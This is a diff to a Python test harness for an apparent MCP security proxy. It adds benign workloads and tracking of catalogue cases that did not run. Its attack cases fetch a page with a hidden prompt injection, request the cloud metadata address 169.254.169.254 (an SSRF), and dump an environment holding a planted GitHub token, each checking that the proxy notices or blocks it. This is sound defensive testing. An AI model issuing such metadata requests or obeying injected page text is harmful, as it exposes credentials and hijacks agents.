         S = "fetch(REAL)"
         r, e = s.call("fetch", {"url": f"{base}/evil.html"})
-        R.add(
-            "RW1",
-            "Web page with hidden (display:none) injection",
-            "attack",
-            "prompt injection",
-            S,
-            True,
-            noticed(r),
-            (e or texts(r))[:100],
-            owasp=["MCP06"],
-        )
+        R.add("RW1", S, True, noticed(r), (e or texts(r))[:100])
         r, e = s.call("fetch", {"url": "http://169.254.169.254/latest/meta-data/"})
-        R.add(
-            "RW2",
-            "SSRF to the cloud metadata address",
-            "attack",
-            "policy",
-            S,
-            True,
-            blocked(r),
-            owasp=["MCP02"],
-        )
+        R.add("RW2", S, True, blocked(r))
         s.close()
     if "everything" in cmds:
         cmd, env = cmds["everything"]
         s = Session("everything", cmd, env=env, work=w, policy=pol, real=True)
         r, e = s.call("get-env")
-        R.add(
-            "RE1",
-            "Environment dump with a planted token (get-env)",
-            "attack",
-            "secrets in output",
-            "everything(REAL)",
-            True,
-            r is not None and FS.GITHUB_PAT not in dumps(r),
-            owasp=["MCP01"],
-        )
+        R.add("RE1", "everything(REAL)", True, r is not None and FS.GITHUB_PAT not in dumps(r))
         s.close()
 
 
@@ -1216,6 +960,15 @@ def benign_workloads(w: Path, cmds: dict, port: int) -> dict[str, tuple[list, di
             {},
             [
                 ("add", "tools/call", {"name": "add", "arguments": {"a": 2, "b": 3}}, True),
+            ],
+        ),
+        "stateless(sim)": (  # the 2026-07-28 protocol: every request carries _meta
+            STATELESS,
+            {},
+            [
+                ("add", "tools/call", {"name": "add_numbers", "arguments": {"a": 2, "b": 3}}, True),
+                ("note", "tools/call", {"name": "get_note", "arguments": {"id": "standup"}}, True),
+                ("prompt", "prompts/get", {"name": "summarise", "arguments": {"id": "1"}}, True),
             ],
         ),
     }
@@ -1437,10 +1190,11 @@ def sc_benign_and_latency(w: Path, pol: Path, cmds: dict, port: int, reps: int) 
     )
     subprocess.run([GIT, "-C", str(repo2), "reset", "-q", "--hard", "HEAD~3"], check=True)
     for name, (cmd, env, ops) in benign_workloads(w, cmds, port).items():
-        real = name != "benign(sim)"
+        real = not name.endswith("(sim)")
+        era = "modern" if name.startswith("stateless") else "legacy"
         try:
-            d = Session(name + "-direct", cmd, env=env, work=w, policy=None, proxied=False)
-            p = Session(name + "-proxied", cmd, env=env, work=w, policy=pol, real=real)
+            d = Session(name + "-direct", cmd, env=env, work=w, policy=None, proxied=False, era=era)
+            p = Session(name + "-proxied", cmd, env=env, work=w, policy=pol, real=real, era=era)
         except MCPError as exc:
             R.skipped.append(f"{name}: {exc}")
             continue
@@ -1450,9 +1204,6 @@ def sc_benign_and_latency(w: Path, pol: Path, cmds: dict, port: int, reps: int) 
         flagged_t = sorted(n for n, t in ptl.items() if noticed(t))
         R.add(
             f"BL-{name}",
-            f"{len(dtl)} tool definitions from {name} listed unchanged",
-            "benign",
-            "description",
             label,
             real,
             not hidden and not flagged_t,
@@ -1475,10 +1226,6 @@ def sc_benign_and_latency(w: Path, pol: Path, cmds: dict, port: int, reps: int) 
                         same = (not det) or strip_volatile(rd) == strip_volatile(res)
                         R.add(
                             f"BC-{name}-{lbl}"[:40],
-                            f"{name}: {lbl} passes through clean"
-                            + (" and identical" if det else ""),
-                            "benign",
-                            "result",
                             label,
                             real,
                             clean and same,
@@ -1497,6 +1244,16 @@ def pct(xs: list[float], q: float) -> float:
     k = (len(xs) - 1) * q
     lo, hi = int(k), min(int(k) + 1, len(xs) - 1)
     return xs[lo] + (xs[hi] - xs[lo]) * (k - lo)
+
+
+def not_run(real_found: list[str]) -> list[str]:
+    """Catalogue cases that did not run (real-server cases only count when servers exist)."""
+    ran = {c.id for c in R.cases}
+    return [
+        cid
+        for cid, c in CATALOG.items()
+        if cid not in ran and (real_found or not c.get("real_server"))
+    ]
 
 
 def summarize(elapsed: float, real_found: list[str]) -> dict:
@@ -1547,6 +1304,7 @@ def summarize(elapsed: float, real_found: list[str]) -> dict:
         "false_positive_ids": [c.id for c in benign if not c.passed],
         "robustness_checks": len(robust),
         "robustness_failed": [c.id for c in robust if not c.passed],
+        "not_run": not_run(real_found),
         "crash_count": len(R.crashes),
         "crashes": R.crashes,
         "skipped": R.skipped,
@@ -1573,6 +1331,7 @@ def markdown(s: dict) -> str:
         f"| Benign checks | {s['benign_checks']} |",
         f"| False positives | {s['false_positives']} ({s['false_positive_rate']:.1%}) |",
         f"| Robustness checks failed | {', '.join(s['robustness_failed']) or 'none'} |",
+        f"| Catalogue cases not run | {', '.join(s['not_run']) or 'none'} |",
         f"| Proxy crashes | {s['crash_count']} |",
         f"| Latency p50 direct / proxied | {L['direct_p50_ms']} / {L['proxied_p50_ms']} ms "
         f"({L['overhead_p50_ms']:+} ms) |",
@@ -1658,6 +1417,7 @@ def main(argv: list[str] | None = None) -> int:
             ("sampling/elicitation", sc_abuse),
             ("transport chaos", sc_chaos),
             ("slow/timeouts", sc_slow),
+            ("stage 2: 2026-07-28, confirmation, taint, pinning", sc_stage2),
         ]:
             print(f"- {name}")
             try:
@@ -1665,13 +1425,13 @@ def main(argv: list[str] | None = None) -> int:
             except Exception as exc:  # a scenario that cannot run is a failure, not a skip
                 R.add(
                     f"ERR-{name}"[:30],
-                    f"scenario '{name}' raised {exc!r}"[:200],
-                    "robustness",
-                    "harness",
                     name,
                     False,
                     False,
                     repr(exc)[:200],
+                    title=f"scenario '{name}' raised {exc!r}"[:200],
+                    kind="robustness",
+                    category="harness",
                 )
         if cmds:
             print("- real servers with planted data")
@@ -1697,7 +1457,13 @@ def main(argv: list[str] | None = None) -> int:
     if os.environ.get("TESTENV_KEEP") != "1":
         shutil.rmtree(w, ignore_errors=True)
     gating_miss = [c for c in R.cases if c.kind == "attack" and not c.hard and not c.passed]
-    bad = gating_miss or s["false_positives"] or s["crash_count"] or s["robustness_failed"]
+    bad = (
+        gating_miss
+        or s["false_positives"]
+        or s["crash_count"]
+        or s["robustness_failed"]
+        or s["not_run"]
+    )
     return 1 if bad else 0
 
 
